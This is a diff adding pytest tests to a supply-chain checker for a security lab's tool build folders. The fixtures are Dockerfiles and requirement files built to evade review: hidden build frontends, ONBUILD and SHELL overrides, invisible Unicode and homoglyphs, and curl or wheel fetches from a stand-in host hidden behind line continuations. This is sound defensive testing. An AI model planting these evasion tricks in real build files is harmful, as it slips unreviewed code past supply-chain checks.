@@ -2522,6 +2522,132 @@ def load_check_repo(root: Path, monkeypatch):
     return mod
 
 
+# What Docker acts on and no check of build folders read, whatever signs the tool. Before, a parser directive was
+# refused for the kinds none and gosumdb alone. The first five hand the file to another build program, fetched by name.
+UNREAD = {
+    "another builder after //": ("// syntax=lab-canary.example.test/frontend:1\nFROM base\n", "begins with '//'"),
+    "another builder after #!": ("#!/x\n// syntax=lab-canary.example.test/frontend:1\nFROM base\n", "begins with #!"),
+    "another builder behind a byte order mark": ("\ufeff# syntax=lab-canary.example.test/frontend:1\nFROM base\n", "byte order mark"),
+    "another builder as JSON": ('{"syntax": "lab-canary.example.test/frontend:1"}\n', "begins with '{\"syntax\":'"),
+    "another builder": ("# syntax=lab-canary.example.test/frontend:1\nFROM base\n", "a parser directive"),
+    "another escape character": ("# escape=`\nFROM base\n", "a parser directive"),
+    "a step kept for a later stage": ("FROM base AS early\nONBUILD RUN npm install other\nFROM early\n", "begins with 'ONBUILD'"),
+    "a file kept for a later stage": ("FROM base AS early\n  ONBUILD ADD https://lab-canary.example.test/x /x\nFROM early\n", "begins with 'ONBUILD'"),
+    "another shell": ('FROM base\nSHELL ["npm", "--prefix", "/opt/tool"]\nRUN --network=none rebuild\n', "begins with 'SHELL'"),
+    "a word in small letters": ("FROM base\nrun true\n", "begins with 'run'"),
+    "a here-document": ("FROM base\nRUN <<EOT\ncurl lab-canary.example.test\nEOT\n", "begins with 'curl'"),
+    "a form feed": ("FROM base\nRUN true\x0c && cp /opt/knight/x /opt/tool/x\n", "the character U+000C"),
+    "a carriage return": ("FROM base\r\nRUN true\n", "the character U+000D"),
+    "a line separator": ("FROM base\nRUN true\u2028cp /x /y\n", "the character U+2028"),
+    "two backslashes": ("FROM base\nRUN true \\\\ \nONBUILD RUN npm install other\n", "ends in two backslashes"),
+    "a backslash and an odd space": ("FROM base\nRUN true \\\u00a0\nONBUILD RUN npm install other\n", "begins with 'ONBUILD'"),
+    # Where Docker goes on to the next line and `_logical_lines` did not, or the other way round.
+    "a comment inside an instruction": ("FROM base\nRUN true \\\n# note\n  && curl https://lab-canary.example.test/x\n", "Dockerfile:3: a comment or an empty line inside"),
+    "an empty line inside an instruction": ("FROM base\nRUN true \\\n\n  && curl https://lab-canary.example.test/x\n", "Dockerfile:3: a comment or an empty line inside"),
+    "a blank after the backslash": ("FROM base\nRUN true \\ \n  && curl https://lab-canary.example.test/x\n", "Dockerfile:2: a blank after the backslash"),
+    "a tab after the backslash": ("FROM base\nADD \\\t\n  https://lab-canary.example.test/x /x\n", "Dockerfile:2: a blank after the backslash"),
+    "a comment that seems to go on": ("FROM base\n# note \\\nRUN curl https://lab-canary.example.test/x\n", "Dockerfile:2: a comment that ends in a backslash"),
+    # A file whose lines begin with known words, and marks no editor shows.
+    "a file written in place": ("FROM base\nCOPY <<CMD /x\nENV A=1\nCMD\n", "Dockerfile:2: COPY takes a here-document"),
+    "a step written in place": ("FROM base\nRUN <<CMD\nENV A=1\nCMD\n", "Dockerfile:2: RUN takes a here-document"),
+    "a zero width space": ("FROM base\nRUN true\u200b\n", "the character U+200B"),
+    "a right to left mark": ("FROM base\n# \u202e note\n", "the character U+202E"),
+    "a word joiner": ("FROM base\nRUN true\u2060\n", "the character U+2060"),
+    "a byte order mark further down": ("FROM base\nRUN true\ufeff\n", "the character U+FEFF"),
+    # More that shows as nothing or turns the line round, and what looks like another letter.
+    "a soft hyphen": ("FROM base\nRUN true\u00ad\n", "the character U+00AD"),
+    "an Arabic letter mark": ("FROM base\nRUN true\u061c\n", "the character U+061C"),
+    "a Mongolian vowel separator": ("FROM base\nRUN true\u180e\n", "the character U+180E"),
+    "a variation selector": ("FROM base\nRUN true\ufe0f\n", "the character U+FE0F"),
+    "a tag character": ("FROM base\n# note\U000e0061\n", "the character U+E0061"),
+    "a grapheme joiner": ("FROM base\nRUN true\u034f\n", "the character U+034F"),
+    "a Hangul filler": ("FROM base\nRUN true\u3164\n", "the character U+3164"),
+    "an empty Braille cell": ("FROM base\nRUN true\u2800\n", "the character U+2800"),
+    "a Cyrillic letter in a program's name": ("FROM base\nRUN \u0441url x\n", "the character U+0441"),
+    "an accent in a comment": ("FROM base\n# caf\u00e9\n", "the character U+00E9"),
+    # A place Docker reads another way than the rules of a build folder do.
+    "quotes in a place": ('FROM base\nCOPY x /opt/knight/"../tool"/x\n', "holds the word '/opt/knight/\"../tool\"/x'"),
+    "single quotes in a place": ("FROM base\nCOPY x /opt/knight/'..'/tool/x\n", "COPY holds the word"),
+    "a backslash in a place": ("FROM base\nCOPY x /opt/knight/\\../tool/x\n", "COPY holds the word"),
+    "quotes in a WORKDIR": ('FROM base\nWORKDIR /opt/knight/"../tool"\n', "WORKDIR holds the word"),
+    "a WORKDIR as an array": ('FROM base\nWORKDIR ["/opt/tool"]\n', "WORKDIR holds the word"),
+    "a source in quotes": ('FROM base\nCOPY --from=mine "/opt/knight/x" /opt/tool/x\n', "COPY holds the word"),
+    "a stage in quotes": ('FROM base\nCOPY --from="mine" /opt/knight/x /opt/tool/x\n', "COPY holds the word '--from=\"mine\"'"),
+    "two slashes in a source": ("FROM base\nCOPY --from=mine //opt/knight/x /opt/tool/x\n", "holds the word '//opt/knight/x'"),
+    "two slashes in a place": (f"FROM base\nADD --checksum=sha256:{'c' * 64} https://downloads.example.com/x //opt/tool/x\n", "ADD holds the word '//opt/tool/x'"),
+    "a step to the folder itself": ("FROM base\nCOPY x /opt/./knight/x\n", "COPY holds the word"),
+    "the same at the end": ("FROM base\nCOPY --from=mine /opt/knight/. /opt/tool\n", "COPY holds the word"),
+    "two slashes in an array": ('FROM base\nCOPY ["x", "//opt/tool/x"]\n', "holds the word '//opt/tool/x'"),
+    "an array with more behind it": ('FROM base\nCOPY ["x", "/opt/tool/x"] y\n', "COPY holds the word"),
+    # A mount whose words no check knows for what Docker makes of them.
+    "a flag in quotes": ('FROM base\nRUN --network=none --mount=type="bind",source=.,target=/x true\n', "RUN holds the flag"),
+    "a flag with a backslash": ("FROM base\nRUN --mount=type=b\\ind,source=.,target=/x true\n", "RUN holds the flag"),
+    "a flag with a variable": ("ARG T=bind\nFROM base\nRUN --mount=type=$T,source=.,target=/x true\n", "RUN holds the flag"),
+    "two slashes over two lines": ("FROM base\nCOPY x /\\\n/opt/tool/x\n", "Dockerfile:2: COPY holds the word '//opt/tool/x'"),
+    "the last line goes on": ("FROM base\nCOPY x //opt/tool/x \\\n", "COPY holds the word"),
+}
+
+
+@pytest.mark.parametrize("kind", supply.TRUST_KINDS)
+@pytest.mark.parametrize("shape", UNREAD)
+def test_a_build_folder_of_any_kind_holds_no_word_its_checks_would_pass_over(tmp_path, kind, shape):
+    text, said = UNREAD[shape]
+    (tmp_path / "lab-tool").mkdir()
+    (tmp_path / "lab-tool" / "Dockerfile").write_bytes(text.encode("utf-8"))
+    row = supply.TrustRow("lab-tool", kind, "", "", "", b"", ("downloads.example.com",), ("x",), 7)
+    entry = {"tool": "lab-tool", "version": "1", "signer": {"kind": kind, "identity": ""}, "signature": "", "artifacts": []}
+    problems = supply.pin_problems(tmp_path / "lab-tool", entry, row)
+    assert any(problem.startswith("lab-tool/Dockerfile:") and said in problem for problem in problems), problems
+
+
+def test_the_words_of_an_honest_dockerfile_are_read_and_a_folder_with_no_lock_is_too(repo):
+    folder = repo / "lab-tool"
+    folder.mkdir()
+    honest = ("# a comment\n\nARG BASE=x\nFROM base AS one\nLABEL a=b\nENV A=1 \\\n    ONBUILD=2\n# cafe, a word's mark\n\nWORKDIR /opt\nADD https://downloads.example.com/a/x /x\n  COPY --chmod=0444 ./x ../y ./\nCOPY [\"x y\", \"/x\"]\nRUN --mount=type=cache,target=/c true \\\n  && SHELL=1 echo \"$HOME\" //x\n"
+              "USER 65532\nENTRYPOINT [\"/x\"]\nCMD []\n")
+    (folder / "Dockerfile").write_text(honest, encoding="utf-8")
+    assert supply.unread_words(folder) == [] and supply.lock_problems(repo) == []
+    # Knight's own tools and a tool's second image hold no tool lock; the same words are asked of them.
+    (folder / "Dockerfile").write_text(honest + "ONBUILD RUN true\n", encoding="utf-8")
+    with (repo / "zap-active" / "Dockerfile").open("a", encoding="utf-8") as f:
+        f.write('SHELL ["/bin/sh"]\n')
+    problems = supply.lock_problems(repo)
+    assert [problem.partition(", which")[0] for problem in problems] == [
+        "lab-tool/Dockerfile:19: begins with 'ONBUILD'", f"zap-active/Dockerfile:{len((repo / 'zap-active' / 'Dockerfile').read_text().splitlines())}: begins with 'SHELL'"]
+
+
+def test_a_dockerfile_that_is_not_utf_8_is_named_in_a_folder_with_no_lock_too(repo):
+    # With a lock the checks of its kind could not read the file and said so; with none nobody did.
+    with (repo / "zap-active" / "Dockerfile").open("ab") as f:
+        f.write(b"# caf\xe9\nONBUILD RUN true\n")
+    [problem] = supply.lock_problems(repo)
+    assert problem.startswith("zap-active/Dockerfile: is not UTF-8, so no check of build folders reads it")
+
+
+@pytest.mark.parametrize("folder", ["zap", "garak"])
+@pytest.mark.parametrize(("lines", "said"), [
+    ("RUN apt-\\\nget install -y x\n", "RUN fetches during the build (apt-get)"), ("ADD https:\\\n//lab-canary.example.test/x /x\n", "ADD fetches during the build (://)"),
+    ("FROM docker.io/library/debian\\\n:13\n", "docker.io/library/debian:13"),
+], ids=["a program", "an address", "a base"])
+def test_a_word_cut_over_two_lines_is_read_whole_as_docker_reads_it(repo, folder, lines, said):
+    # The checks put a space where Docker puts nothing, so none of the three was seen. zap is held by a digest, garak by hashes.
+    path = repo / folder / "Dockerfile"
+    path.write_text(path.read_text(encoding="utf-8").rstrip("\n") + "\n" + lines, encoding="utf-8")
+    problems = supply.lock_problems(repo)
+    assert any(problem.startswith(f"{folder}/Dockerfile") and said in problem for problem in problems), problems
+
+
+@pytest.mark.parametrize(("folder", "file"), [("garak", "requirements.txt"), ("pyrit", "requirements.txt"), ("pyrit", "overrides.txt")])
+def test_a_comment_that_ends_in_a_backslash_hides_no_requirement(repo, folder, file):
+    # pip installs the wheel, from a host no trust row names, and the check read one long comment.
+    path = repo / folder / file
+    kept = path.read_text(encoding="utf-8").rstrip("\n")
+    evil = f"evil @ https://lab-canary.example.test/evil-1.0-py3-none-any.whl --hash=sha256:{'c' * 64}\n"
+    path.write_text(f"{kept}\n  # note \\\n{evil}", encoding="utf-8")
+    said = f"{folder}/{file}:{len(kept.splitlines()) + 1}: a comment that ends in a backslash"
+    assert any(problem.startswith(said) for problem in supply.lock_problems(repo)), supply.lock_problems(repo)
+
+
 def test_check_tool_locks_refuses_what_lock_problems_refuses_and_an_untracked_lock(repo, monkeypatch):
     gitrepo.init(repo)
     gitrepo.stage(repo, ".")
